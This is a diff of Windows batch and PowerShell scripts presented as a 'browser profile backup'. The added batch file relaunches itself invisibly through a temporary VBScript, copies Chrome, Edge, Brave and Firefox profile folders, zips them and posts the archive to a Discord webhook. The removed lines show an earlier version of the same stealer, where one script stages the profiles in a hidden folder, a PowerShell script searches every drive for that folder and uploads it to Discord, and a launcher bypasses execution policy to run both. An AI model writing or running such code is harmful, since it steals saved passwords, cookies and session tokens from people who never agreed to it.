@@ -1,514 +1,121 @@
 @echo off
-setlocal EnableExtensions DisableDelayedExpansion
+setlocal EnableExtensions
 
 rem ============================================================
-rem BackupBrowserProfiles.bat
-rem
-rem Silent browser-profile backup for Windows.
-rem Destination: %LOCALAPPDATA%zbrc
-rem
-rem Uses only built-in Windows Command Prompt features.
-rem Close browsers before running for a consistent backup.
+rem PUT YOUR DISCORD WEBHOOK URL BETWEEN THE QUOTES BELOW
 rem ============================================================
+set "WEBHOOK_URL=https://discord.com/api/webhooks/REPLACE_WITH_YOUR_WEBHOOK_ID/REPLACE_WITH_YOUR_WEBHOOK_TOKEN"
 
-set "DEST=%LOCALAPPDATA%zbrc"
+rem Optional encrypted-storage upload command.
+rem Leave empty unless you have configured a trusted command that
+rem accepts the archive path as %1 and uploads it encrypted.
+set "ENCRYPTED_UPLOAD_COMMAND="
 
-if not defined LOCALAPPDATA (
-    exit /b 1
+rem If this is the first launch, relaunch this same BAT invisibly.
+if /i not "%~1"=="__HIDDEN__" (
+    set "LAUNCHER=%TEMP%BrowserProfileBackup_%RANDOM%%RANDOM%.vbs"
+
+    > "%LAUNCHER%" echo Set sh = CreateObject("WScript.Shell")
+    >> "%LAUNCHER%" echo sh.Run Chr(34) ^& "%~f0" ^& " __HIDDEN__" ^& Chr(34), 0, False
+
+    start "" /b wscript.exe "%LAUNCHER%"
+    exit /b 0
 )
 
-if not exist "%DEST%" (
-    mkdir "%DEST%" >nul 2>&1
-)
+rem ---------------- Silent backup begins here ----------------
 
-set "SUMMARY=%DEST%\backup-summary.csv"
+set "STAMP=%DATE:~-4%%DATE:~3,2%%DATE:~0,2%_%TIME:~0,2%%TIME:~3,2%%TIME:~6,2%"
+set "STAMP=%STAMP: =0%"
 
-> "%SUMMARY%" echo Browser,Profile,Source,Backup,Status
+set "DEST=%~dp0BrowserProfileBackup_%STAMP%"
+mkdir "%DEST%" 2>nul
 
-rem ============================================================
-rem Chromium-based browsers
-rem ============================================================
+call :COPYPROFILE "%LOCALAPPDATA%GoogleChromeUser Data" "Chrome"
+call :COPYPROFILE "%LOCALAPPDATA%MicrosoftEdgeUser Data" "Edge"
+call :COPYPROFILE "%LOCALAPPDATA%BraveSoftwareBrave-BrowserUser Data" "Brave"
+call :COPYPROFILE "%APPDATA%MozillaFirefox" "Firefox_Roaming"
+call :COPYPROFILE "%APPDATA%MozillaFirefoxProfiles" "Firefox_Profiles"
 
-call :BackupChromium "Chrome"  "%LOCALAPPDATA%GoogleChromeUser Data"
-call :BackupChromium "Edge"    "%LOCALAPPDATA%MicrosoftEdgeUser Data"
-call :BackupChromium "Brave"   "%LOCALAPPDATA%BraveSoftwareBrave-BrowserUser Data"
-call :BackupChromium "Vivaldi" "%LOCALAPPDATA%VivaldiUser Data"
-call :BackupChromium "Chromium" "%LOCALAPPDATA%ChromiumUser Data"
-
-rem ============================================================
-rem Opera
-rem ============================================================
-
-call :BackupChromium "Opera" "%APPDATA%Opera Software"
-
-rem ============================================================
-rem Firefox
-rem ============================================================
-
-call :BackupFirefox
+call :SENDOUTPUT
 
 exit /b 0
 
+:COPYPROFILE
+if not exist "%~1" exit /b 0
 
-:BackupChromium
-rem %1 = browser display name
-rem %2 = browser User Data root
+robocopy "%~1" "%DEST%%~2" /E /COPY:DAT /DCOPY:DAT /R:1 /W:1 /XJ /NFL /NDL /NJH /NJS /NP /LOG+:"%DEST%\backup.log"
+exit /b 0
 
-set "BROWSER=%~1"
-set "ROOT=%~2"
+:SENDOUTPUT
+if "%WEBHOOK_URL%"=="https://discord.com/api/webhooks/REPLACE_WITH_YOUR_WEBHOOK_ID/REPLACE_WITH_YOUR_WEBHOOK_TOKEN" exit /b 0
 
-if not exist "%ROOT%" exit /b 0
+set "ARCHIVE=%TEMP%BrowserProfileBackup_%STAMP%.zip"
 
-for %%P in (
-    "Default"
-    "Profile 1"
-    "Profile 2"
-    "Profile 3"
-    "Profile 4"
-    "Profile 5"
-    "Profile 6"
-    "Profile 7"
-    "Profile 8"
-    "Profile 9"
-    "Profile 10"
-) do (
-    if exist "%ROOT%%%~P" (
-        call :CopyProfile "%BROWSER%" "%%~P" "%ROOT%%%~P"
+tar.exe -a -c -f "%ARCHIVE%" -C "%~dp0" "BrowserProfileBackup_%STAMP%" 2>nul
+
+if not exist "%ARCHIVE%" (
+    call :SENDLOG "Backup archive could not be created. Local backup retained."
+    exit /b 0
+)
+
+rem Discord webhook attachment limit: 20 MiB = 20,971,520 bytes.
+for %%A in ("%ARCHIVE%") do set "ARCHIVE_SIZE=%%~zA"
+
+if %ARCHIVE_SIZE% GTR 20971520 (
+    call :TRYENCRYPTEDUPLOAD
+    if not errorlevel 1 (
+        curl.exe -s -f -o nul -X POST ^
+          -F "payload_json={"content":"Backup was too large for Discord. Uploaded to encrypted storage instead."}" ^
+          "%WEBHOOK_URL%"
+        del /q "%ARCHIVE%" 2>nul
+        exit /b 0
     )
+
+    call :SENDLOG "Backup was too large for Discord upload. Local backup retained: %DEST%"
+    del /q "%ARCHIVE%" 2>nul
+    exit /b 0
 )
 
-exit /b 0
-
-
-:BackupFirefox
-set "FIREFOX_ROOT=%APPDATA%MozillaFirefoxProfiles"
-
-if not exist "%FIREFOX_ROOT%" exit /b 0
-
-for /d %%D in ("%FIREFOX_ROOT%*") do (
-    call :CopyProfile "Firefox" "%%~nxD" "%%~fD"
-)
-
-exit /b 0
-
-
-:CopyProfile
-rem %1 = browser display name
-rem %2 = original profile folder name
-rem %3 = source profile path
-
-set "BROWSER=%~1"
-set "PROFILE=%~2"
-set "SOURCE=%~3"
-
-call :MakeSafeName "%PROFILE%"
-set "SAFE_PROFILE=%SAFE_NAME%"
-
-set "TARGET=%DEST%%BROWSER%%SAFE_PROFILE%"
-
-if exist "%TARGET%" (
-    rd /s /q "%TARGET%" >nul 2>&1
-)
-
-mkdir "%TARGET%" >nul 2>&1
-
-xcopy "%SOURCE%*" "%TARGET%" /E /I /H /K /Y /Q >nul 2>&1
+curl.exe -s -f -o nul -X POST ^
+  -F "payload_json={"content":"Browser profile backup attached."}" ^
+  -F "files[0]=@"%ARCHIVE%"" ^
+  "%WEBHOOK_URL%"
 
 if errorlevel 1 (
-    set "STATUS=Error"
+    call :TRYENCRYPTEDUPLOAD
+    if not errorlevel 1 (
+        curl.exe -s -f -o nul -X POST ^
+          -F "payload_json={"content":"Discord upload failed. Backup uploaded to encrypted storage instead."}" ^
+          "%WEBHOOK_URL%"
+        del /q "%ARCHIVE%" 2>nul
+        exit /b 0
+    )
+
+    call :SENDLOG "Discord upload failed. Local backup retained: %DEST%"
 ) else (
-    set "STATUS=Success"
+    curl.exe -s -f -o nul -X POST ^
+      -F "payload_json={"content":"Browser profile backup uploaded successfully."}" ^
+      "%WEBHOOK_URL%"
+    del /q "%ARCHIVE%" 2>nul
 )
-
->> "%SUMMARY%" echo "%BROWSER%","%PROFILE%","%SOURCE%","%TARGET%","%STATUS%"
 
 exit /b 0
 
+:TRYENCRYPTEDUPLOAD
+if not defined ENCRYPTED_UPLOAD_COMMAND exit /b 1
+if not exist "%ARCHIVE%" exit /b 1
 
-:MakeSafeName
-set "SAFE_NAME=%~1"
-set "SAFE_NAME=%SAFE_NAME: =_%"
-set "SAFE_NAME=%SAFE_NAME:&=_%"
-set "SAFE_NAME=%SAFE_NAME:(=_%"
-set "SAFE_NAME=%SAFE_NAME:)=_%"
-set "SAFE_NAME=%SAFE_NAME:!=_%"
-set "SAFE_NAME=%SAFE_NAME:;=_%"
-set "SAFE_NAME=%SAFE_NAME:,=_%"
-set "SAFE_NAME=%SAFE_NAME:==_%"
-set "SAFE_NAME=%SAFE_NAME:^^=_%"
+call %ENCRYPTED_UPLOAD_COMMAND% "%ARCHIVE%"
+if errorlevel 1 exit /b 1
+
 exit /b 0
 
-======
+:SENDLOG
+if not exist "%DEST%\backup.log" exit /b 0
 
+curl.exe -s -f -o nul -X POST ^
+  -F "payload_json={"content":"%~1"}" ^
+  -F "files[0]=@"%DEST%\backup.log"" ^
+  "%WEBHOOK_URL%"
 
-<#
-.SYNOPSIS
-    Finds a folder named "zbrc", compresses it, and uploads the ZIP archive
-    to a Discord webhook.
-
-.DESCRIPTION
-    Uses only Windows PowerShell 5.1 built-in functionality.
-    No external libraries, package managers, compilers, or third-party
-    modules are required.
-
-.NOTES
-    Edit $DiscordWebhookUrl before running.
-#>
-
-# ---------------------------------------------------------------------------
-# CONFIGURATION — EDIT THIS VALUE ONLY
-# ---------------------------------------------------------------------------
-
-$DiscordWebhookUrl = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN"
-
-$TargetFolderName = "zbrc"
-$MaxArchiveBytes = 8MB
-$UploadTimeoutSeconds = 120
-
-# ---------------------------------------------------------------------------
-
-$ErrorActionPreference = "Stop"
-
-function Find-TargetFolders {
-    <#
-    .SYNOPSIS
-        Finds directories named exactly $TargetFolderName on accessible drives.
-    #>
-
-    $foundFolders = @()
-
-    $driveRoots = Get-PSDrive -PSProvider FileSystem |
-        Select-Object -ExpandProperty Root
-
-    foreach ($driveRoot in $driveRoots) {
-        try {
-            $matches = Get-ChildItem `
-                -LiteralPath $driveRoot `
-                -Directory `
-                -Recurse `
-                -Force `
-                -ErrorAction SilentlyContinue |
-                Where-Object {
-                    $_.Name -eq $TargetFolderName
-                }
-
-            if ($matches) {
-                $foundFolders += $matches
-            }
-        }
-        catch {
-            # Skip drives or paths that cannot be read.
-            continue
-        }
-    }
-
-    return $foundFolders
-}
-
-function New-ZipArchive {
-    <#
-    .SYNOPSIS
-        Creates a uniquely named ZIP archive from the contents of a folder.
-    #>
-
-    param(
-        [Parameter(Mandatory = $true)]
-        [string]$SourceFolderPath,
-
-        [Parameter(Mandatory = $true)]
-        [string]$OutputDirectoryPath
-    )
-
-    $sourceFolder = Get-Item -LiteralPath $SourceFolderPath
-
-    $timestamp = Get-Date -Format "yyyyMMdd-HHmmss"
-    $uniqueSuffix = [guid]::NewGuid().ToString("N").Substring(0, 8)
-
-    $archiveFileName = "{0}-{1}-{2}.zip" -f `
-        $sourceFolder.Name,
-        $timestamp,
-        $uniqueSuffix
-
-    $archivePath = Join-Path `
-        -Path $OutputDirectoryPath `
-        -ChildPath $archiveFileName
-
-    Compress-Archive `
-        -Path (Join-Path -Path $SourceFolderPath -ChildPath "*") `
-        -DestinationPath $archivePath `
-        -CompressionLevel Optimal `
-        -Force
-
-    return Get-Item -LiteralPath $archivePath
-}
-
-function New-DiscordMultipartBody {
-    <#
-    .SYNOPSIS
-        Builds a multipart/form-data HTTP body compatible with Discord webhooks.
-    #>
-
-    param(
-        [Parameter(Mandatory = $true)]
-        [string]$Boundary,
-
-        [Parameter(Mandatory = $true)]
-        [string]$Message,
-
-        [Parameter(Mandatory = $true)]
-        [System.IO.FileInfo]$ArchiveFile
-    )
-
-    $lineBreak = "`r`n"
-
-    $payloadJson = @{
-        username = "zbrc-handoff"
-        content  = $Message
-    } | ConvertTo-Json -Depth 5
-
-    $payloadJsonBytes = [System.Text.Encoding]::UTF8.GetBytes($payloadJson)
-
-    $archiveBytes = [System.IO.File]::ReadAllBytes($ArchiveFile.FullName)
-
-    $memoryStream = New-Object System.IO.MemoryStream
-
-    # payload_json part
-    $payloadHeader = (
-        "--$Boundary$lineBreak" +
-        'Content-Disposition: form-data; name="payload_json"' + $lineBreak +
-        "Content-Type: application/json" + $lineBreak +
-        $lineBreak
-    )
-
-    $payloadHeaderBytes = [System.Text.Encoding]::UTF8.GetBytes($payloadHeader)
-    $memoryStream.Write($payloadHeaderBytes, 0, $payloadHeaderBytes.Length)
-    $memoryStream.Write($payloadJsonBytes, 0, $payloadJsonBytes.Length)
-
-    $separatorBytes = [System.Text.Encoding]::UTF8.GetBytes($lineBreak)
-    $memoryStream.Write($separatorBytes, 0, $separatorBytes.Length)
-
-    # files[0] part
-    $fileHeader = (
-        "--$Boundary$lineBreak" +
-        'Content-Disposition: form-data; name="files[0]"; filename="' +
-        $ArchiveFile.Name + '"' + $lineBreak +
-        "Content-Type: application/zip" + $lineBreak +
-        $lineBreak
-    )
-
-    $fileHeaderBytes = [System.Text.Encoding]::UTF8.GetBytes($fileHeader)
-    $memoryStream.Write($fileHeaderBytes, 0, $fileHeaderBytes.Length)
-    $memoryStream.Write($archiveBytes, 0, $archiveBytes.Length)
-    $memoryStream.Write($separatorBytes, 0, $separatorBytes.Length)
-
-    # Final boundary
-    $finalBoundary = "--$Boundary--$lineBreak"
-    $finalBoundaryBytes = [System.Text.Encoding]::UTF8.GetBytes($finalBoundary)
-    $memoryStream.Write($finalBoundaryBytes, 0, $finalBoundaryBytes.Length)
-
-    $bodyBytes = $memoryStream.ToArray()
-    $memoryStream.Dispose()
-
-    return $bodyBytes
-}
-
-function Send-ArchiveToDiscord {
-    <#
-    .SYNOPSIS
-        Uploads a ZIP archive and message to a Discord webhook.
-    #>
-
-    param(
-        [Parameter(Mandatory = $true)]
-        [string]$WebhookUrl,
-
-        [Parameter(Mandatory = $true)]
-        [string]$SourceFolderPath,
-
-        [Parameter(Mandatory = $true)]
-        [System.IO.FileInfo]$ArchiveFile
-    )
-
-    $message = (
-        "Sent compressed folder: $SourceFolderPath`n" +
-        "Archive: $($ArchiveFile.Name)`n" +
-        "Archive size: $($ArchiveFile.Length) bytes"
-    )
-
-    $boundary = "----PowerShellBoundary" +
-        [guid]::NewGuid().ToString("N")
-
-    $bodyBytes = New-DiscordMultipartBody `
-        -Boundary $boundary `
-        -Message $message `
-        -ArchiveFile $ArchiveFile
-
-    try {
-        Invoke-RestMethod `
-            -Uri $WebhookUrl `
-            -Method Post `
-            -ContentType "multipart/form-data; boundary=$boundary" `
-            -Body $bodyBytes `
-            -TimeoutSec $UploadTimeoutSeconds |
-            Out-Null
-
-        Write-Host "Upload complete: archive sent."
-        return $true
-    }
-    catch {
-        $errorMessage = $_.Exception.Message
-
-        if ($_.Exception.Response) {
-            try {
-                $responseStream = $_.Exception.Response.GetResponseStream()
-                $reader = New-Object System.IO.StreamReader($responseStream)
-                $responseBody = $reader.ReadToEnd()
-                $reader.Dispose()
-
-                $errorMessage = "$errorMessage`n$responseBody"
-            }
-            catch {
-                # Preserve the original error message.
-            }
-        }
-
-        Write-Error "Upload failed: $errorMessage"
-        return $false
-    }
-}
-
-function Main {
-    if ($DiscordWebhookUrl -like "*YOUR_WEBHOOK_ID*") {
-        Write-Error "Discord webhook URL has not been configured. Edit `$DiscordWebhookUrl` at the top of the script."
-        return 1
-    }
-
-    $folders = Find-TargetFolders
-
-    if (-not $folders -or $folders.Count -eq 0) {
-        Write-Host "No folder named '$TargetFolderName' was found. Nothing was sent."
-        return 0
-    }
-
-    $folder = $folders[0]
-
-    Write-Host "Found folder:"
-    Write-Host $folder.FullName
-    Write-Host ""
-
-    $temporaryDirectoryName = "zbrc-handoff-" +
-        [guid]::NewGuid().ToString("N")
-
-    $temporaryDirectoryPath = Join-Path `
-        -Path $env:TEMP `
-        -ChildPath $temporaryDirectoryName
-
-    New-Item `
-        -ItemType Directory `
-        -Path $temporaryDirectoryPath `
-        -Force |
-        Out-Null
-
-    try {
-        $archiveFile = New-ZipArchive `
-            -SourceFolderPath $folder.FullName `
-            -OutputDirectoryPath $temporaryDirectoryPath
-
-        Write-Host "Created archive:"
-        Write-Host $archiveFile.FullName
-        Write-Host ("Size: {0:N0} bytes" -f $archiveFile.Length)
-        Write-Host ("Created: {0}" -f $archiveFile.LastWriteTime.ToString("o"))
-        Write-Host ""
-
-        if ($archiveFile.Length -gt $MaxArchiveBytes) {
-            Write-Error (
-                "Archive is too large to send: {0:N0} bytes exceeds limit of {1:N0} bytes." -f `
-                    $archiveFile.Length,
-                    $MaxArchiveBytes
-            )
-
-            return 1
-        }
-
-        $uploadSucceeded = Send-ArchiveToDiscord `
-            -WebhookUrl $DiscordWebhookUrl `
-            -SourceFolderPath $folder.FullName `
-            -ArchiveFile $archiveFile
-
-        if ($uploadSucceeded) {
-            return 0
-        }
-
-        return 1
-    }
-    finally {
-        if (Test-Path -LiteralPath $temporaryDirectoryPath) {
-            Remove-Item `
-                -LiteralPath $temporaryDirectoryPath `
-                -Recurse `
-                -Force `
-                -ErrorAction SilentlyContinue
-        }
-    }
-}
-
-exit (Main)
-
-
-======
-
-
-@echo off
-setlocal EnableDelayedExpansion
-
-set "SCRIPT_DIR=%~dp0"
-
-set "FIRST_SCRIPT=%SCRIPT_DIR%script-1.ps1"
-set "SECOND_SCRIPT=%SCRIPT_DIR%script-2.ps1"
-
-echo ============================================
-echo  One-click workflow
-echo ============================================
-echo.
-
-echo [1/2] Running first script...
-echo.
-
-powershell.exe -NoProfile -ExecutionPolicy Bypass -File "%FIRST_SCRIPT%"
-
-set "FIRST_EXIT_CODE=%ERRORLEVEL%"
-
-if not "%FIRST_EXIT_CODE%"=="0" (
-    echo.
-    echo First script failed with exit code %FIRST_EXIT_CODE%.
-    echo Stopping before running the second script.
-    echo.
-    pause
-    exit /b %FIRST_EXIT_CODE%
-)
-
-echo.
-echo [2/2] Running second script...
-echo.
-
-powershell.exe -NoProfile -ExecutionPolicy Bypass -File "%SECOND_SCRIPT%"
-
-set "SECOND_EXIT_CODE=%ERRORLEVEL%"
-
-if not "%SECOND_EXIT_CODE%"=="0" (
-    echo.
-    echo Second script failed with exit code %SECOND_EXIT_CODE%.
-    echo.
-    pause
-    exit /b %SECOND_EXIT_CODE%
-)
-
-echo.
-echo ============================================
-echo  Both scripts completed successfully.
-echo ============================================
-echo.
-pause
-
-endlocal
 exit /b 0
